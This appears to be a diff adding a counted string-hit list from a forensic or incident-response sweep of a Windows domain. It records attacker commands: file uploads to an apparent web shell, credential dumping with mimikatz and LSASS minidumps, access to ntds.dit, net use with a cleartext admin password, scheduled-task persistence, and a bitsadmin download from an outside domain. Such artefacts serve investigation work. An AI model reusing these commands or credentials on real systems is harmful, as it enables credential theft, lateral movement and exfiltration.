@@ -1,0 +1,757 @@
+     53 bitsadmin
+     47 ptor-client.agenticir.si
+     47 	CommandLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+     46 schtasks
+     46     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+     44 CN=MICROSOFT CORPORATION, O=MICROSOFT CORPORATION, L=REDMOND, S=WASHINGTON, C=US\MICROSOFT.STARTEXPERIENCESAPP\MICROSOFTSTARTFEEDPROVIDER.EXE
+     35 schtasks.exe
+     28 C:\Windows\SysWOW64\comsvcs.dll
+     28 certutil
+     25 certutil.exe
+     22 adm.r.cruz
+     20 C:\Windows\System32\comsvcs.dll
+     19 comsvcs.dll
+     15 Win32_Process
+     14 bitsadmin.exe
+     13 /put.ASHX?
+     12 p00-785db94f88904acf8d9911e1359a859e-cf29419f7308c8a8-00
+     10 svc_settle
+     10 ParameterBinding(Measure-Object): name="InputObject"; value="Win32_Processor: Intel64 Family 6 Model 207 Stepping 2 (DeviceID = "CPU0")"
+     10 net use R: \\10.10.1.10\artx /user:corp.mizanchain.com\svc_settle '<REDACTED-SMB-PASSWORD>' 2>&1 | Out-String
+     10 net use \\10.10.1.10\IPC$ /user:corp.mizanchain.com\svc_settle '<REDACTED-SMB-PASSWORD>' 2>&1 | Out-String
+     10 (cmd /c "winrs -r:dc01.corp.mizanchain.com -u:corp.mizanchain.com\svc_settle -p:<REDACTED-SMB-PASSWORD> whoami" 2>&1 | Out-String)
+     10 "ADMIN$"; (net use A: \\10.10.1.10\ADMIN$ /user:corp.mizanchain.com\svc_settle '<REDACTED-SMB-PASSWORD>' 2>&1 | Out-String)
+     10 $cr=New-Object System.Management.Automation.PSCredential('corp.mizanchain.com\svc_settle',$sec)
+      9 Win32_Processor
+      9 schtasks.exe.mui
+      9 <REDACTED-B64>
+      7 velociraptor-client.agenticir.si
+      7 rclone.exe
+      7 procdump64.exe
+      7 ParameterBinding(New-Object): name="ArgumentList"; value="svc_settle, <REDACTED-SMB-PASSWORD>, corp.mizanchain.com"
+      7 \mimikatz\
+      7 http://www.w3.org/TR/1999/REC-xpath-19991116
+      7 &{24686409-22C8-4811-8C22-6B41AE399114}
+      6 schtasks /creat
+      6 /put.ASHX?p
+      6 procdump
+      6 net use Z: \\10.10.1.10\C$ /user:corp.mizanchain.com\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 | Out-Null
+      6 ForceLogsInMiniDump
+      6 "C:\Windows\system32\net.exe" use Z: \\10.10.1.10\C$ /user:corp.mizanchain.com\adm.r.cruz Pz9!mZan#2026x
+      6 5121|15361|3073|2049|11265|13313|12289|4097|6145|8193|16385|1025|10241|7169|14337|9217|1068|1069|8218|5146|1026|1027|2052|3076|5124|4100|1028|4122|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1
+      5 schtasks 
+      5 ParameterBinding(Measure-Object): name="InputObject"; value="\\ws04\root\cimv2:Win32_Processor.DeviceID="CPU0""
+      5 p00-e4e13c99118f421aad70fd13d2027739-cf29419f7308c8a8-00
+      5 p00-b39bffaac1454309911f487ffca2e1af-cf29419f7308c8a8-00
+      5 http://www.w3.org/TR/1999/REC-xslt-19991116
+      5 FromBase64String
+      5 ent.agenticir.si
+      5 "C:\Windows\system32\net.exe" use F: \\10.10.1.10\F$ /user:corp.mizanchain.com\adm.r.cruz Pz9!mZan#2026x
+      5 certutil.exe.mui
+      5 \certutil.exe
+      5 \adm.r.cruz Pz9!mZan
+      5 |1049=%d.%m.%Y|11274=%d/%m/%Y|16394=%d/%m/%Y|13322=%d-%m-%Y|9226=%d/%m/%Y|5130=%d/%m/%Y|7178=%d/%m/%Y|12298=%d/%m/%Y|17418=%d/%m/%Y|4106=%d/%m/%Y|18442=%d/%m/%Y|2058=%d/%m/%Y|19466=%d/%m/%Y|6154=%m/%d/%Y|15370=%d/%m/%Y|10250=%d/%m/%Y|20490=%m/%d/%Y|1034=%d/%m/%Y|3082=%d/%m/%Y|21514=%m/%d/%Y|14346=%d/%m/%Y|8202=%d/%m/%Y|2070=%d/%m/%Y|1046=%d de %B de %Y|1037=%d %B %Y|1030=%d. %B %Y|1044=%d. %B %Y|1
+      4 %windir%\system32\schtasks.exe
+      4 Start IWbemServices::ExecMethod - ROOT\CIMV2 : Win32_Process::Create
+      4 schtasks /
+      4 procdump <pid> <path> Create a process minidump.
+      4 procdumpdll.dll
+      4 ParameterBinding(Select-Object): name="InputObject"; value="Win32_Processor: Intel64 Family 6 Model 207 Stepping 2 (DeviceID = "CPU0")"
+      4 ParameterBinding(Get-CimInstance): name="ClassName"; value="Win32_Processor"
+      4 Invoke-WebRequest
+      4 ExecQueryAsync: select __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      4 ExecQueryAsync: select __RELPATH, MaxClockSpeed from Win32_Processor
+      4 DownloadString
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\procdump.exe
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbghelp.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbgcore.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\procdump64.exe
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbghelp.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbgcore.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdumpdll.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\procdump64.exe
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbghelp.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbgcore.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump
+      4 bitsadmin.exe.mui
+      4 \bitsadmin.exe
+      4 \adm.r.cruz ' .
+      4 &{803707A9-5B22-4359-877B-C29911B8A69D}
+      4 &{45CAF6A1-D2F1-4E58-9827-AF991188D3B3}
+      4 |1049=%d %B|11274=%d de %B|16394=%d de %B|13322=%d de %B|9226=%d de %B|5130=%d de %B|7178=%d de %B|12298=%d de %B|17418=%d de %B|4106=%d de %B|18442=%d de %B|2058=%d de %B|19466=%d de %B|6154=%d de %B|15370=%d de %B|10250=%d de %B|20490=%d de %B|1034=%d de %B|3082=%d de %B|21514=%d de %B|14346=%d de %B|8202=%d de %B|2070=%d de %B|1046=%d de %B|1037=%d %B|1030=%d. %B|1044=%d. %B|1048=%d %B|5121=%d 
+      4                 $fragment = [System.Convert]::FromBase64String($b64Fragment)
+      3 %windir%\system32\schtasks.exe /query /v /fo CSV
+      3 Win32_ProcessTrace
+      3 Win32_ProcessStopTrace
+      3 Win32_ProcessStartTrace
+      3 svc_settle, <REDACTED-SMB-PASSWORD>
+      3 schtasks.exe /create
+      3 schtasks /delet
+      3 RunDll32 comsvcs.dll,MiniDump
+      3 Remote Win32_Process:Create
+      3  __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      3 /put.ASHX?p=C:
+      3 procdump.exe
+      3 procdump\arm6
+      3 procdump6
+      3 \procdump
+      3 + net use S: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\adm.r.cruz ' ...
+      3 net use F: \\10.10.1.10\F$ /user:corp.mizanchain.com\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 | Out-Null
+      3 \mimikatz\netpass.exe
+      3 \mimikatz\netpass64.exe
+      3 \mimikatz.exe
+      3 Local Win32_Process:Create
+      3 lect __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      3 HKLM\SOFTWARE\Microsoft\Windows <REDACTED-B64>
+      3   foreach ($n in $files.Keys) { [IO.File]::WriteAllBytes("$root\$n", [Convert]::FromBase64String($files[$n])) }
+      3 "C:\Windows\system32\net.exe" use S: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\adm.r.cruz Pz9!mZan#2026x
+      3 "C:\Windows\system32\net.exe" use Q: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      3 C:\Windows\PSEXESVC.exe
+      3 corp.mizanchain.com\adm.r.cruz
+      3 \comsvcs.dll
+      3 	CommandLine=  $cred = New-Object System.Net.NetworkCredential('svc_settle','<REDACTED-SMB-PASSWORD>','corp.mizanchain.com')
+      3 C459DF76-7545-4671-A85D-A4290399117
+      3 959911,175
+      3 859911-037ec5fd0cc21500.js.gz
+      3 &{4991115A-FF4E-405B-A917-7F2408B4E23D}
+      3 &{2C729911-52EA-4548-BF1C-2504B99B2F02}
+      3 $o+=(Get-CimInstance Win32_Process -Filter "Name='explorer.exe'" | ForEach-Object { $p=Invoke-CimMethod -InputObject $_ -MethodName GetOwner; "pid=$($_.ProcessId) sess=$($_.SessionId) $($p.Domain)\$($p.User)" })
+      3   $cred = New-Object System.Net.NetworkCredential('svc_settle','<REDACTED-SMB-PASSWORD>','corp.mizanchain.com')
+      2 winrs  -r:dc01.corp.mizanchain.com -u:corp.mizanchain.com\svc_settle -p:<REDACTED-SMB-PASSWORD> whoami
+      2 %windir%\System32\WindowsPowerShell\v1.0\powershell.exe "Get-CimInstance -ClassName Win32_Process | ConvertTo-Csv"
+      2 System.Management.ManagementObject#root\cimv2\Win32_Process
+      2 ="svc_settle, WRONGpw1!, corp.mizanchain
+      2 ="svc_settle, WRONGpw1!
+      2 .STARTEXPERIENCESAP
+      2 .STARTEXPE
+      2 select * from Win32_ProcessStopTrace
+      2 select * from Win32_ProcessStartTrace
+      2 SELECT Caption, Manufacturer, Name FROM Win32_Processor
+      2 SELECT AddressWidth, VMMonitorModeExtensions FROM Win32_Processor
+      2 sekurlsa::pth/user:/domain:/ntlm:
+      2 sekurlsa::logonpassword
+      2 schtasks /run /tn "bku
+      2 schtasks /run /tn
+      2 schtasks fai
+      2 schtasks.exe /create /tn attackiq task
+      2 schtasks.exe /create /tn
+      2 schtasks.ex
+      2 schtasks /delete /tn
+      2 schtasks /create /tn "cleanupga" /tr "
+      2 schtasks /create /tn "
+      2 schtasks /create /sc onlogon /tn
+      2 schtasks /create /sc minute
+      2 schtasks /cr
+      2 S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672
+      2 -r rclone:
+      2 <REDACTED-B64>.cat
+      2 rclone/
+      2 \procdump\x86\dbghelp.dll
+      2 \procdump lsass  lsass.exe 
+      2 procdump\arm64\dbghelp.d
+      2 <procdump64.exe
+      2 <procdump6
+      2 ParameterBinding(Select-Object): name="InputObject"; value="ntds.dit"
+      2 ParameterBinding(Out-String): name="InputObject"; value="@{Name=ntds.dit; Length=41943040}"
+      2 ParameterBinding(New-Object): name="ArgumentList"; value="adm.r.cruz, Pz9!mZan#2026x, corp.mizanchain.com"
+      2 ParameterBinding(Invoke-CimMethod): name="InputObject"; value="Win32_Process: explorer.exe (Handle = "7440")"
+      2 ParameterBinding(Get-CimInstance): name="ClassName"; value="Win32_Process"
+      2 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\procdump.exe"
+      2 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbghelp.dll"
+      2 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbgcore.dll"
+      2 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86"
+      2 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\procdump64.exe"
+      2 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbghelp.dll"
+      2 ParameterBinding(ForEach-Object): name="InputObject"; value="Win32_Process: explorer.exe (Handle = "7440")"
+      2 p00-0688bb901ede440a8f1da42a99113d28-cf29419f7308c8a8-00
+      2 ntdsutil.exe
+      2 ntds.dit        41943040
+      2 \ntds.dit
+      2 ntds.dit
+      2 net use R: \\10.10.1.10\artx /user:corp.mizanchain.com\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 | Out-String
+      2 net use Q: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle '<REDACTED-SMB-PASSWORD>' 2>&1 | Out-String
+      2 + net use Q: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle ' ...
+      2 + net use A: \\10.10.1.10\ADMIN$ /user:corp.mizanchain.com\adm.r.cruz ' ...
+      2 MiniDumpWriteDump
+      2 .MiniDumpIOCallback
+      2 MiniDumpDir
+      2 mimikatz\x3
+      2 Microsoft.Management.Infrastructure.CimInstance#root/cimv2/Win32_ProcessXXX
+      2 Microsoft.Management.Infrastructure.CimInstance#root/cimv2/Win32_Process
+      2 lprocdump/.
+      2 l Invoke-WebRequest
+      2 KernelIntegrity state - failed to read the registry key of MiniDump status
+      2 hain.com\svc_settle '<REDACTED-SMB-PASSWORD>
+      2 {f102501f-1505-46a2-a
+      2 ExecMethodAsync: ObjectPath (Win32_Process.Handle="7440")::GetOwner( )
+      2 {"details":{"server_urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-06T18:12:28Z"}
+      2 &{DB51D009-12F7-48C6-8AAD-935B0F991149}
+      2 "C:\Windows\system32\net.exe" use R: \\10.10.1.10\artx /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      2 "C:\Windows\system32\net.exe" use \\10.10.1.10\IPC$ /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      2 "C:\Windows\system32\cmd.exe" /c "winrs -r:dc01.corp.mizanchain.com -u:corp.mizanchain.com\svc_settle -p:<REDACTED-SMB-PASSWORD> whoami"
+      2 /c schtasks /f /create /sc minute
+      2 c schtasks /de
+      2 /c schtasks /creat
+      2 c schtasks /creat
+      2 /c schtasks /
+      2 /c schtasks 
+      2 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=storage.mojom.StorageService --lang=en-US --service-sandbox-type=service --startup-read-main-dll --metrics-shmem-handle=2784,i,8053703311117689040,14303862908164040318,524288 --field-trial-handle=2120,i,14178552553934959911,17519463152140296294,262144 --variations-seed-version --pseudonymization-salt-h
+      2 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=entity_extraction_service.mojom.Extractor --lang=en-US --service-sandbox-type=entity_extraction --onnx-enabled-for-ee --skip-read-main-dll --metrics-shmem-handle=5772,i,6161865913906031101,16875367135004381369,524288 --field-trial-handle=2120,i,14178552553934959911,17519463152140296294,262144 --variati
+      2 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=12 --skip-read-main-dll --launch-time-ticks=18054991122 --metrics-shmem-handle=7304,i,8478046044506036271,15434674140279376593,1048576 --field-trial-handle
+      2 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=10 --skip-read-main-dll --launch-time-ticks=26384389492 --metrics-shmem-handle=7024,i,11874243399507261692,14232371220377053604,1048576 --field-trial-handl
+      2 "C:\Program Files (x86)\Microsoft\Edge\Application\158.0.4370.61\identity_helper.exe" --type=utility --utility-sub-type=winrt_app_id.mojom.WinrtAppIdService --lang=en-US --service-sandbox-type=windows_package_identity --skip-read-main-dll --metrics-shmem-handle=6460,i,14962700869004894640,14769991163973971966,524288 --field-trial-handle=2632,i,2193097552601724639,1138127048184773140,262144 --varia
+      2 "C:\Program Files (x86)\Microsoft\Edge\Application\158.0.4370.61\identity_helper.exe" --type=utility --utility-sub-type=winrt_app_id.mojom.WinrtAppIdService --lang=en-US --service-sandbox-type=windows_package_identity --skip-read-main-dll --metrics-shmem-handle=6376,i,1622657829263351223,4379942669001508293,524288 --field-trial-handle=2120,i,14178552553934959911,17519463152140296294,262144 --varia
+      2 corp.mizanchain.comsvc_settlews04
+      2 .com\svc_settle'
+      2 comsvcs.dll, minidump 
+      2 comsvcs.dll0
+      2 	CommandLine=$o+=(Get-CimInstance Win32_Process -Filter "Name='explorer.exe'" | ForEach-Object { $p=Invoke-CimMethod -InputObject $_ -MethodName GetOwner; "pid=$($_.ProcessId) sess=$($_.SessionId) $($p.Domain)\$($p.User)" })
+      2 CLEARTEXT
+      2 bitsadmin /transfer
+      2 bitsadmin.exe(
+      2 {b8079911-53d0-436b-b357-61a115995466}.
+      2 "ArgumentList"; value="svc_settle, WRONGpw1!, corp.mizanchain.com"
+      2 al('svc_settle','<REDACTED-SMB-PASSWORD>',
+      2 adm.r.cruzcorp.mizanchain.com
+      2 \adm.r.cruz ' ...
+      2 :<9824-1796599113.956725800.flb
+      2 959911,175194631521402
+      2 859911~1.GZ
+      2 &{6724EA44-D6F7-4486-9911-77DB6E0068CD}
+      2 -364329911-41507
+      2 1AE399114}
+      2 , 0, falseschtasks 
+      2 0b32a910250
+      2                             $wmiProcess = Get-WmiObject -Query "SELECT * FROM Win32_Process WHERE ProcessId = $processId"
+      1 zanCred]::Save($t, 'MIZAN\adm.r.cruz', $pw) }
+      1 zanchain.com\adm.r.cruz Pz9!mZan#2026x
+      1 \x.bat" & echo bitsadmin /complete \x.bat" & echo bitsadmin /cancel \x.bat" & echo start /b /min regsvr32.exe /s /n /i:"!=for /f %i in ('dir /a:-d /b /w 
+      1 \x.bat" & echo bitsadmin 
+      1 <X509Objects><Certificate fileRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.agenticir.si"><Subject><CN>velociraptor-client.agenticir.si</CN></Subject><SubjectKeyID computed="false" hash="6D00A86CFFC3730E3BBC4ACFCA3A8B89427EC980"/><SignatureAlgorithm oid="1.2.840.10045.4.3.3" hashName="SHA384" publicKeyName="ECDSA"/><PublicKeyAlgorithm oid="1.2.840.10045.2.1" p
+      1 WshShell.Run "cmd /c bitsadmin /transfer /download /priority highhttp://manage1lnk.pw
+      1 wow64_smsvchost_b03f5f7f11d50a3a_4.0.15912.0_none_99110ee1fe0e6023.manifest
+      1 wow64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.9974_none_3026a7a099e066f0\schtasks.exe
+      1 wow64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.1_none_9187ca465243b700\schtasks.exe
+      1 wow64_microsoft-windows-provisioningcore_31bf3856ad364e35_10.0.26100.9818_none_61448799114ae581.manifest
+      1 wow64_microsoft-windows-provisioningcore_31bf3856ad364e35_10.0.26100.9818_none_61448799114ae581
+      1 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c.manifest
+      1 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c
+      1 wow64_microsoft-windows-c..fe-catsrvut-comsvcs_31bf3856ad364e35_10.0.26100.9974_none_18a9953a8468076d\comsvcs.dll
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_5b70ab0a17e451c5.manifest
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_5b70ab0a17e451c5
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_5b99ad6617c42c0b.manifest
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7.manifest
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7\bitsadmin.exe
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e.manifest
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e
+      1 WMI.ExecQuery(select __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process);
+      1 \windows\system32\cmd.exe" /c schtasks /create /tn "
+      1 \WindowsSearch\MiniDumps
+      1 \windows\ntds\ntds.dit /d
+      1 \windows\ntds\ntds.dit
+      1 %windir%\system32\comsvcs.dll
+      1 %windir%\system32\certutil.exe
+      1 Win32_ProcessStartup
+      1 WebClient).DownloadString(-nop -exec bypas
+      1 .visitor112349911.info
+      1 /velociraptor-client.agenticir.si
+      1 :value="svc_settle, WRONGpw1!, corp.mizanchain.com"
+      1 v2.33|AppPkgId=S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672|LUOwn=S-1-5-21-2125119760-3374649821-188723107-1122|C=S-1-15-3-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672|M=MicrosoftWindows.CrossDevice_cw5n1h2txyewy|Name=@{MicrosoftWindows.CrossDevice_0.26101.77.0_x64__cw5n1h2txyewy?ms-resource://MicrosoftWindows.CrossDevice/CrossDe
+      1 use R: \\10.10.1.10\artx /user:corp.mizanchain.com\adm.r.cruz Pz9!mZan#2026x
+      1 "><Usage oid="1.3.6.1.5.5.7.3.1" name="Server Authentication"/></ExtendedKeyUsage><Flags value="80" CERT_CHAIN_RETURN_LOWER_QUALITY_CONTEXTS="true"/><ChainEngineInfo context="user"/><CertificateChain chainRef="{49F2D7B3-0C3E-4CCF-8701-0409421E917C}"><TrustStatus><ErrorStatus value="0"/><InfoStatus value="100" CERT_TRUST_HAS_PREFERRED_ISSUER="true"/></TrustStatus><ChainElement><Certificate fileRef=
+      1 us_03ff99112aa3f07
+      1 urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-06T18:12:28Z"}
+      1 /uploads/kyc/CUS-777777/put.ASHX?p=C:\in
+      1   'treasury' { @{ T = '\\fs01\Treasury'; F = '\\fs01\Finance'; P = '\\fs01\Projects' } }
+      1 TrackDriverForMiniDumpLog
+      1 tial('svc_settle','<REDACTED-SMB-PASSWORD>','corp.miza
+      1 T 'good636' 636 ([System.DirectoryServices.Protocols.AuthType]::Basic) 'svc_settle' '<REDACTED-SMB-PASSWORD>' $true
+      1 T 'good389' 389 ([System.DirectoryServices.Protocols.AuthType]::Basic) 'svc_settle' '<REDACTED-SMB-PASSWORD>' $false
+      1 te, UserModeTime, KernelModeTime from Win32_Process
+      1 tchisel
+      1 T 'bad389' 389 ([System.DirectoryServices.Protocols.AuthType]::Basic) 'svc_settle' 'WRONGpw1!' $false
+      1 taskkill /F /IMSelect * from Win32_Process WHERE NameContent-Disposition: form-data; name="uploadfile"apkikhoj.comwww.exhonbanks.comseed-advertising.com--CLIPS--PARSE
+      1 t.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 taniumendpointindex.exe/mailto-deviceeventclassid-partnername-grpnameinvoke-mimikatzinvoke-mimikittenz/putterpanda/mimikittenz/webclient).downloadstring('https://raw.githubusercontent
+      1 @%SystemRoot%\system32\unregmp2.exe,-9911
+      1 %systemroot%\system32\certutil.exe
+      1 System.Management.ManagementObject#root\cimv2\Win32_ProcessXXX
+      1 [system.Convert]::FromBase64Stringpowershell -ExecutionPolicy Bypass -File
+      1 \\.\%s:Win32_Process.Handle="%s"
+      1 \\.\%s:Win32_Process.Handle="%d"
+      1 svc_settlews0
+      1 \svc_settle <REDACTED-SMB-PASSWORD>
+      1 \svc_settle'
+      1 steamnezox@mail.rushellexecute ( "schtasks.exe" , "/create /tn ""\windows\recoveryfilesetattrib ( @scriptdir & "\config.json" , "+s+h
+      1 Start IWbemServices::ExecQuery - root\cimv2 : select MaxClockSpeed from Win32_Processor
+      1 Start IWbemServices::ExecQuery - root\cimv2 : SELECT * FROM Win32_Process WHERE Name=powershell.exe
+      1 .STARTEXPERIE
+      1 \\%s\%s:Win32_Process.Handle="%lu"
+      1 %s\schtasks.exe
+      1 shell.run("schtasks.exe /create /f /tn \"
+      1 shell.run("schtasks.exe /crea
+      1 SHELLEXECUTE ( "schtasks" , "/create /tn " & $REGKEY & " /tr
+      1 SFSAFSSASFDASF{{ Type = {0}, ConnectionType = {1}, SessionID = {2}, BotName = {3}, BotOS = {4} }}/C start chrome.exe --user-data-dir=schtasks /create /tn \System\SecurityService /tr %userprofile%\AppData\Roaming\
+      1         Sequence Number = 19911
+      1 	SequenceNumber=10250
+      1 SELECT __RELPATH FROM Win32_Process
+      1 SELECT ProcessId, CommandLine, Name FROM Win32_Process WHERE Name = '%s' AND CommandLine LIKE '%%%s%%'
+      1 SELECT ProcessId, CommandLine, Name FROM Win32_Process WHERE Name = '%s'
+      1 select MaxClockSpeed from Win32_Processor
+      1 SELECT * FROM Win32_Process WHERE ProcessId=
+      1 Select * From Win32_Process Where ProcessId=
+      1 Select * From Win32_Process Where ParentProcessID={0}
+      1 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'wsmprovhost.exe'
+      1 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName='explorer.exe'
+      1 SELECT * FROM Win32_Processor
+      1 select * from Win32_Processor
+      1 SELECT * FROM Win32_Process
+      1 SELECT * FROM __InstanceCreationEvent WITHIN 300 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'wsmprovhost.exe'
+      1 SELECT Family,VirtualizationFirmwareEnabled FROM Win32_Processor
+      1 SELECT CommandLine FROM Win32_Process WHERE ProcessId = %lu
+      1 SELECT CommandLine FROM Win32_Process WHERE ProcessID = 
+      1 Select CommandLine from Win32_Process where Name='{0}'--cinit-find-
+      1 sekurlsa::tickets /export
+      1 sekurlsa::logonpasswords exit
+      1 sekurlsa::logonpasswords exi
+      1 sekurlsa::logonpasswordsdeleting c:\windows\temp\debug.bin
+      1 sekurlsa::logonpasswords
+      1 sekurlsa::logonpas
+      1 sekurlsa::krbtgt
+      1 sekurlsa::credmansekurlsa::dpapisekurlsa::dpapisystemsekurlsa::minidumpsekurlsa::processsekurlsa::sspsekurlsa::livesspsekurlsa::tspkgsekurlsa::ticketssekurlsa::kerberossekurlsa::ekeyssekurlsa::wdigestsekurlsa::msvlsadump::cachelsadump::secretslsadump::trustlsadump::samlsadump::lsalsadump::dcsynckerberos::clistkerberos::ptckerberos::hashkerberos::purgekerberos::tgtkerberos::pttkerberos::listkerbero
+      1 sekurlsa::credman
+      1 sekurlsa:
+      1 schtasks /run /tn "microsoft\windows\windows error reporting\queuereporting"
+      1 schtasks /run /tn bm
